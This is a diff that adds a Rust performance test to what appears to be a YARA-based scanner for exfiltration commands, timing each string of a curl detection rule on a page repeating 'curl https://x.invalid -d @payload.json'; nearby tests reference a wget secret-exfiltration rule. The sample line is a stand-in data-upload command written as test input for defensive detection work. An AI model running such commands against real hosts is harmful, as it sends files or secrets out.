@@ -2233,6 +2233,28 @@ mod tests {
         );
     }
 
+    /// Names the string of the curl rule that costs the time when a dense page
+    /// is slow: each string is compiled alone, its time on the page recorded.
+    #[test]
+    fn no_single_curl_string_is_slow_on_a_dense_page() {
+        let page = "curl https://x.invalid -d @payload.json\n".repeat(10_000);
+        let rules = rule_texts();
+        let curl = rules.iter().find(|rule| rule.name == CURL).unwrap();
+        let mut slow = Vec::new();
+        for (id, def) in &curl.strings {
+            let source =
+                format!("rule probe {{ strings: ${id} = {def} condition: ${id} or true }}");
+            let engine = YaraEngine::new(&source).unwrap();
+            let started = Instant::now();
+            let report = engine.scan_within(page.as_bytes(), Duration::from_secs(60));
+            let took = started.elapsed();
+            if report.is_err() || took > Duration::from_secs(1) {
+                slow.push(format!("{id}: {took:?}"));
+            }
+        }
+        assert!(slow.is_empty(), "slow strings: {slow:?}");
+    }
+
     #[test]
     fn wget_fires_on_secret_forms_and_not_on_words() {
         let wget = "exfil_wget_sensitive_payload";
